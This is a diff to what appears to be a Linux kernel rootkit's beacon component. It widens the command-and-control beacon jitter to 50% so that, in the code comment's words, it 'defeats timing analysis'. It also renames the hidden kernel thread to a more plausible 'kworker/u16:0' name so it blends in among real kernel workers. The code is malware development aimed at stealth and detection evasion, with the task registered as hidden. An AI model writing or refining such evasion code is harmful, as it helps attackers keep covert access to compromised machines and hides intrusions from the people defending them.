@@ -29,7 +29,7 @@
 #define BEACON_INTERVAL 3600
 #endif
 #ifndef BEACON_JITTER
-#define BEACON_JITTER 20          /* ±20% */
+#define BEACON_JITTER 50          /* ±50% — wider window defeats timing analysis */
 #endif
 #ifndef BEACON_STARTUP_JITTER
 #define BEACON_STARTUP_JITTER 300
@@ -78,7 +78,7 @@ static int beacon_thread_fn(void *data)
     sd_register_hidden_task(current);
 
     /* Rename kthread to blend in (shows as innocuous kernel worker name) */
-    strncpy(current->comm, "kworker/u:0h", TASK_COMM_LEN - 1); current->comm[TASK_COMM_LEN - 1] = '\0';
+    strncpy(current->comm, "kworker/u16:0", TASK_COMM_LEN - 1); current->comm[TASK_COMM_LEN - 1] = '\0';
 
     /* ── startup jitter: random delay before first beacon ──────────────── */
     if (BEACON_STARTUP_JITTER > 0) {
@@ -119,7 +119,7 @@ out:
 notrace int beacon_init(void)
 {
 #if BEACON_ENABLED
-    beacon_thread = kthread_run(beacon_thread_fn, NULL, "kworker/u:0h");
+    beacon_thread = kthread_run(beacon_thread_fn, NULL, "kworker/u16:0");
     if (IS_ERR(beacon_thread)) {
         beacon_thread = NULL;
         return 0;   /* non-fatal */
